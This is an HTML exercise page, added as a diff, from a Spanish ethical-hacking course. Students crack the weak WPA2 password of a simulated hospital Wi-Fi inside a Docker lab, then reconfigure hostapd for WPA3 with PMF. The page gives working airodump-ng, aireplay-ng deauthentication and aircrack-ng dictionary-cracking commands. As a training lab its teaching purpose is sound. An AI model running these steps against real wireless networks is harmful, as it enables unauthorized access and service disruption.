@@ -1,0 +1,178 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>E1 · Entrar en una red del hospital y protegerla · Hacking ético</title>
+<link rel="stylesheet" href="../../../assets/estilo.css">
+</head>
+<body>
+<main>
+<nav class="top"><a href="../../../index.html">Hacking ético</a> · <a href="../../index.html">RA2</a> · <a href="../index.html">02 · Atacar y proteger una Wi-Fi</a></nav>
+
+<h1>E1 · Entrar en una red del hospital y protegerla</h1>
+<p class="lead">El Hospital Valdesol cree que la contraseña de una de sus redes Wi-Fi es fácil de adivinar. Compruébalo entrando y después deja la red configurada para que el mismo ataque ya no funcione.</p>
+<dl class="ficha">
+<dt>Teoría</dt><dd><a href="../temas/01-cifrados-de-una-wifi.html">Seguridad Wi-Fi 1</a>, <a href="../temas/02-atacar-una-red-wpa2.html">2</a> y <a href="../temas/03-proteger-la-red.html">3</a></dd>
+<dt>Aprendes</dt><dd>A comprobar si una red WPA2 aguanta un ataque de diccionario y a pasarla a WPA3.</dd>
+<dt>Criterios</dt><dd>b, d, f</dd>
+<dt>Trabajas en</dt><dd><code>ra2/u2-e1/</code></dd>
+<dt>Etiqueta</dt><dd><code>entrega-ra2-u2-e1</code> sobre <code>main</code></dd>
+<dt>Necesitas</dt><dd>Windows o Linux, con Docker en marcha. No hace falta ninguna tarjeta Wi-Fi: las redes son simuladas.</dd>
+</dl>
+
+<h2>Qué entregas</h2>
+<p>En <code>ra2/u2-e1/</code>:</p>
+<div class="tabla"><table><thead><tr><th>Fichero</th><th>Qué lleva</th></tr></thead><tbody>
+<tr><td><code>acceso.json</code></td><td>Los datos de la red y la prueba de que has entrado (pasos 2 y 5).</td></tr>
+<tr><td><code>hostapd.conf</code></td><td>La configuración nueva del punto de acceso (paso 6).</td></tr>
+<tr><td>El resto</td><td><code>docker-compose.yml</code>, <code>LEEME.md</code>, <code>diccionario.txt</code>, <code>.gitignore</code>, <code>.gitattributes</code> y <code>laboratorio/</code>, tal como los deja <code>preparar.py</code>.</td></tr>
+</tbody></table></div>
+<p>Con otra red, <code>acceso.json</code> se parece a esto:</p>
+<div class="cmd"><pre><code>{
+  "nombre": "CLINICA-SOL",
+  "bssid": "02:5e:10:aa:31:07",
+  "canal": 6,
+  "codigo_intranet": "K7QM-2XRT-9WBA"
+}</code></pre></div>
+<p>Ni la contraseña antigua ni la nueva se entregan.</p>
+
+<h2 class="step"><span class="n">1</span>Prepara el laboratorio</h2>
+<p>Desde tu repositorio de entregas, con Docker Desktop en marcha:</p>
+<p class="so">Windows · PowerShell</p>
+<div class="cmd"><pre><code>cd ~/hacking-etico/entregas-&lt;tu-usuario&gt;
+git -C ../documentacion-hacking-etico pull
+py ../documentacion-hacking-etico/02-redes-inalambricas/preparar.py u2-e1
+cd ra2/u2-e1
+docker compose up -d
+docker compose logs auditor</code></pre></div>
+<p class="so">macOS / Linux · Terminal</p>
+<div class="cmd"><pre><code>cd ~/hacking-etico/entregas-&lt;tu-usuario&gt;
+git -C ../documentacion-hacking-etico pull
+python3 ../documentacion-hacking-etico/02-redes-inalambricas/preparar.py u2-e1
+cd ra2/u2-e1
+docker compose up -d
+docker compose logs auditor</code></pre></div>
+<p>La última orden tiene que enseñar <code>Laboratorio en marcha: tu tarjeta es wlan0.</code> Si no sale nada, espera unos segundos y repítela.</p>
+<p>Si <code>docker compose up -d</code> termina con un error que nombra al <code>simulador</code>, cierra Docker Desktop, ejecuta <code>wsl --update</code> en PowerShell y vuelve a abrirlo. En <b>Mac</b> esta práctica no funciona, porque el Linux de Docker Desktop no trae Wi-Fi: hazla en un equipo con Windows.</p>
+<figure>
+<svg class="diagrama" viewBox="0 0 720 190" role="img" aria-label="Tu puesto, auditor, ataca con su tarjeta wlan0 la red del hospital, que tiene dos equipos conectados y una intranet. La red de un vecino está fuera de tu alcance"><defs><marker id="la-f" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path class="punta" d="M0 0L10 5L0 10z"/></marker><marker id="la-fa" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="punta-acento" d="M0 0L10 5L0 10z"/></marker><marker id="la-fp" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="punta-peligro" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect class="caja-acento" x="0" y="20" width="190" height="88" rx="8"/><text class="tit" x="95" y="48" text-anchor="middle">auditor</text><text class="peq" x="95" y="70" text-anchor="middle">tu puesto, con la tarjeta</text><text class="mono" x="95" y="92" text-anchor="middle">wlan0</text>
+<path class="linea-peligro discontinua" d="M192 64H278" marker-end="url(#la-fp)"/>
+<rect class="caja-ok" x="280" y="20" width="200" height="88" rx="8"/><text class="tit" x="380" y="52" text-anchor="middle">Red del hospital</text><text class="peq" x="380" y="74" text-anchor="middle">WPA2, contraseña débil</text><text class="peq" x="380" y="93" text-anchor="middle">y una intranet</text>
+<path class="linea" d="M482 64H528" marker-start="url(#la-f)" marker-end="url(#la-f)"/>
+<rect class="caja" x="530" y="32" width="190" height="64" rx="8"/><text class="tit" x="625" y="69" text-anchor="middle">Dos equipos</text>
+<rect class="caja" x="280" y="130" width="200" height="52" rx="8"/><text class="tit" x="380" y="152" text-anchor="middle">Red de un vecino</text><text class="peq" x="380" y="171" text-anchor="middle">fuera de tu alcance</text>
+</svg>
+<figcaption>Todo ocurre dentro de tu equipo: ninguna orden toca una Wi-Fi real.</figcaption>
+</figure>
+<p>Abre <code>LEEME.md</code> y lee el alcance: ahí está el nombre de la única red que puedes atacar.</p>
+
+<h2 class="step"><span class="n">2</span>Encuentra la red</h2>
+<p>Necesitas <b>dos terminales</b>, las dos en la carpeta <code>ra2/u2-e1</code>. Abre una segunda ventana o pestaña y entra en la carpeta:</p>
+<div class="cmd"><pre><code>cd ~/hacking-etico/entregas-&lt;tu-usuario&gt;/ra2/u2-e1</code></pre></div>
+<p>En <b>cada una</b> de las dos, entra en tu puesto:</p>
+<div class="cmd"><pre><code>docker compose exec auditor bash</code></pre></div>
+<p>Desde aquí, y hasta el paso 6, todas las órdenes se escriben <b>dentro del puesto</b>, donde la línea empieza por algo parecido a <code>03aa5150f6bb:/practica#</code>.</p>
+<p>En la <b>terminal 1</b>, a pantalla completa, pon la tarjeta en modo monitor y escucha:</p>
+<div class="cmd"><pre><code>ip link set wlan0 down
+iw dev wlan0 set type monitor
+ip link set wlan0 up
+airodump-ng wlan0</code></pre></div>
+<p>Espera <b>medio minuto</b>. Busca la red de <code>LEEME.md</code> en la columna <code>ESSID</code> y apunta su <code>BSSID</code> y su canal (<code>CH</code>). Para salir, pulsa <b>q</b> dos veces.</p>
+<p>Escríbelos en <code>acceso.json</code> con tu editor, junto con el nombre de la red. El canal va sin comillas.</p>
+
+<h2 class="step"><span class="n">3</span>Captura el saludo</h2>
+<p>En la <b>terminal 1</b>, escucha solo esa red y guarda lo que oigas. Cambia <code>&lt;canal&gt;</code> y <code>&lt;bssid&gt;</code> por los tuyos, sin los signos <code>&lt;</code> y <code>&gt;</code>:</p>
+<div class="cmd"><pre><code>airodump-ng --channel &lt;canal&gt; --bssid &lt;bssid&gt; --write captura wlan0</code></pre></div>
+<p>Déjalo funcionando. Cuando veas debajo los dos equipos conectados, desconéctalos un momento desde la <b>terminal 2</b>:</p>
+<div class="cmd"><pre><code>aireplay-ng --deauth 5 -a &lt;bssid&gt; wlan0</code></pre></div>
+<p>Tienen que salir cinco líneas <code>Sending DeAuth</code>. Los equipos tardan unos 15 segundos en volver. Entonces, en la primera línea de la terminal 1 aparece <code>WPA handshake:</code> y el BSSID. Ya puedes salir con <b>q</b> dos veces.</p>
+<p>Si pasa un minuto y no aparece, repite la orden de la terminal 2. El tráfico queda en <code>captura-01.cap</code>; si lanzas airodump-ng otra vez, en <code>captura-02.cap</code>.</p>
+
+<h2 class="step"><span class="n">4</span>Averigua la contraseña</h2>
+<p>La plantilla trae <code>diccionario.txt</code>, con más de mil contraseñas corrientes. En la <b>terminal 1</b>:</p>
+<div class="cmd"><pre><code>aircrack-ng -w diccionario.txt -b &lt;bssid&gt; captura-01.cap</code></pre></div>
+<p>En unos segundos sale <code>KEY FOUND!</code> con la contraseña entre corchetes. Apúntatela para el paso siguiente, pero <b>no la escribas en ningún fichero de la entrega</b>.</p>
+<p>Si dice que no hay ningún saludo (<code>0 handshake</code>), vuelve al paso 3.</p>
+
+<h2 class="step"><span class="n">5</span>Entra y demuestra el acceso</h2>
+<p>Devuelve la tarjeta al modo infraestructura:</p>
+<div class="cmd"><pre><code>ip link set wlan0 down
+iw dev wlan0 set type managed
+ip link set wlan0 up</code></pre></div>
+<p>Conéctate. Deja las comillas simples: evitan problemas con símbolos como <code>!</code>.</p>
+<div class="cmd"><pre><code>wpa_passphrase '&lt;nombre de la red&gt;' '&lt;contraseña&gt;' &gt; /tmp/wifi.conf
+wpa_supplicant -B -i wlan0 -c /tmp/wifi.conf</code></pre></div>
+<p>El aviso <code>rfkill: Cannot open RFKILL control device</code> no importa. Espera unos segundos y comprueba que estás dentro:</p>
+<div class="cmd"><pre><code>iw dev wlan0 link</code></pre></div>
+<p>Tiene que decir <code>Connected to</code> y el BSSID. Si dice <code>Not connected.</code>, espera un poco y repite. Si sigue igual, cierra el intento con <code>pkill wpa_supplicant</code> y revisa el nombre y la contraseña. Cuando estés dentro, pide una dirección:</p>
+<div class="cmd"><pre><code>udhcpc -i wlan0 -n -q</code></pre></div>
+<p>La última línea se parece a esta. La segunda dirección, la que acaba en <code>.1</code>, es la del servidor:</p>
+<div class="cmd"><pre><code>udhcpc: lease of 10.20.30.57 obtained from 10.20.30.1, lease time 3600</code></pre></div>
+<p>Abre su portada, con la dirección que te haya salido a ti:</p>
+<div class="cmd"><pre><code>curl http://&lt;dirección acabada en .1&gt;</code></pre></div>
+<p>Copia en <code>acceso.json</code>, en <code>codigo_intranet</code>, el código que enseña. El alcance no te permite ir más allá.</p>
+
+<h2 class="step"><span class="n">6</span>Protege la red</h2>
+<p>Ahora eres el equipo azul. Escribe <code>exit</code> en las dos terminales para salir del puesto. Ya solo necesitas una.</p>
+<p>Primero, la contraseña nueva. Crea con tu editor un fichero llamado <code>.env</code> en <code>ra2/u2-e1</code>, con una sola línea. Invéntate una de <b>20 caracteres o más</b>, al azar, con letras, números y guiones:</p>
+<div class="cmd"><pre><code>CLAVE_WIFI=&lt;tu contraseña nueva&gt;</code></pre></div>
+<p>Git ya ignora ese fichero. Antes de cambiar nada, prueba la configuración que tiene ahora el hospital, <code>hostapd.conf</code>:</p>
+<div class="cmd"><pre><code>docker compose run --rm probar</code></pre></div>
+<p>Esta orden pone en marcha otra red con tu <code>hostapd.conf</code>, intenta entrar de tres formas y repite el ataque de desconexión. Con la configuración actual salen tres ✗:</p>
+<div class="cmd"><pre><code>✗ Entra un equipo con WPA3 y la contraseña:    no  (tendría que ser sí)
+✓ Entra un equipo con WPA3, pero sin PMF:      no
+✗ Entra un equipo con WPA2 y la contraseña:    sí  (tendría que ser no)
+✗ El ataque de desconexión echa a un equipo:   sí  (tendría que ser no)</code></pre></div>
+<p>Cambia <code>hostapd.conf</code> con lo que viste en <a href="../temas/03-proteger-la-red.html#hostapd">Seguridad Wi-Fi 3</a> para que la red:</p>
+<ul>
+<li>use WPA3-Personal y no acepte WPA2;</li>
+<li>exija PMF;</li>
+<li>conserve el nombre, el canal y la línea <code>wpa_passphrase=${CLAVE_WIFI}</code>.</li>
+</ul>
+<p>Guarda el fichero y repite la prueba hasta que salgan cuatro ✓. Si dice que la red no arranca, debajo sale la línea que no entiende hostapd.</p>
+<p>El corrector comprueba <code>acceso.json</code> con los datos de tu laboratorio y pone en marcha tu <code>hostapd.conf</code> con otra contraseña. Marca fallo si:</p>
+<ul class="falla">
+<li><code>acceso.json</code> no es un JSON válido, o el nombre, el BSSID, el canal o el código no son los de tu red.</li>
+<li>La contraseña está escrita en <code>hostapd.conf</code>, o has subido <code>.env</code>.</li>
+<li>El punto de acceso no arranca, o has cambiado el nombre de la red o el canal.</li>
+<li>No puede entrar un equipo con WPA3.</li>
+<li>Entra un equipo con WPA2 o sin PMF.</li>
+<li>El ataque de desconexión todavía echa a los equipos.</li>
+</ul>
+
+<h2 class="step"><span class="n">7</span>Pruébalo en tu equipo</h2>
+<p>Primero guarda tu trabajo en un commit: las pruebas solo ven lo que está en commits.</p>
+<div class="cmd"><pre><code>cd ~/hacking-etico/entregas-&lt;tu-usuario&gt;
+git add ra2/u2-e1
+git status</code></pre></div>
+<p>En la lista no tienen que salir <code>.env</code> ni ninguna <code>captura</code>. Si es así:</p>
+<div class="cmd"><pre><code>git commit -m "feat(ra2-u2-e1): acceso a la red y configuración nueva"</code></pre></div>
+<p>Después, con Docker Desktop en marcha, pasa las pruebas públicas:</p>
+<p class="so">Windows · PowerShell</p>
+<div class="cmd"><pre><code>py ../documentacion-hacking-etico/02-redes-inalambricas/pruebas.py u2-e1</code></pre></div>
+<p class="so">macOS / Linux · Terminal</p>
+<div class="cmd"><pre><code>python3 ../documentacion-hacking-etico/02-redes-inalambricas/pruebas.py u2-e1</code></pre></div>
+<p>Tardan menos de un minuto. Tiene que salir <b>✓ pasa las pruebas públicas</b>. Cada ✗ dice qué falla: corrige, haz otro commit y repite. Cuando las pase, apaga tu laboratorio:</p>
+<div class="cmd"><pre><code>docker compose -f ra2/u2-e1/docker-compose.yml down</code></pre></div>
+
+<h2 class="step"><span class="n">8</span>Sube y mira el corrector</h2>
+<div class="cmd"><pre><code>git push</code></pre></div>
+<p>En GitHub, abre tu repositorio y pulsa el icono ✓ o ✗ junto a tu último commit de <code>main</code>. Abre <b>Details</b> en la comprobación <b>Corrector ra2</b>: hay una fila por ejercicio, y se actualiza cuando el docente lanza la corrección.</p>
+
+<h2 class="step"><span class="n">9</span>Etiqueta</h2>
+<p>Puedes etiquetar en cuanto pase las pruebas públicas, sin esperar a la corrección. A partir de ahí, el corrector mira lo que hay en la etiqueta:</p>
+<div class="cmd"><pre><code>git tag -a entrega-ra2-u2-e1 -m "RA2 u2-e1 resuelto"
+git push origin entrega-ra2-u2-e1</code></pre></div>
+<p class="note">Si el corrector marca fallos después de etiquetar, corrígelos, súbelos y <a href="../../../00-fundamentos/01-git/temas/03-remotos-y-reescribir-historia.html#mover-etiqueta">mueve la etiqueta</a>:</p>
+<div class="cmd"><pre><code>git tag -fa entrega-ra2-u2-e1 -m "RA2 u2-e1 resuelto"
+git push --force origin entrega-ra2-u2-e1</code></pre></div>
+
+<nav class="ejercicios" aria-label="Páginas de Atacar y proteger una Wi-Fi"><a href="../temas/03-proteger-la-red.html">← Seguridad Wi-Fi 3 · Proteger la red: WPA3, PMF y contraseñas</a><a href="../index.html">02 · Atacar y proteger una Wi-Fi →</a></nav>
+<footer><span>Hacking ético · Módulo profesional 5025</span></footer>
+</main>
+<script src="../../../assets/nav.js" defer></script>
+<script src="../../../assets/copiar.js" defer></script>
+</body>
+</html>
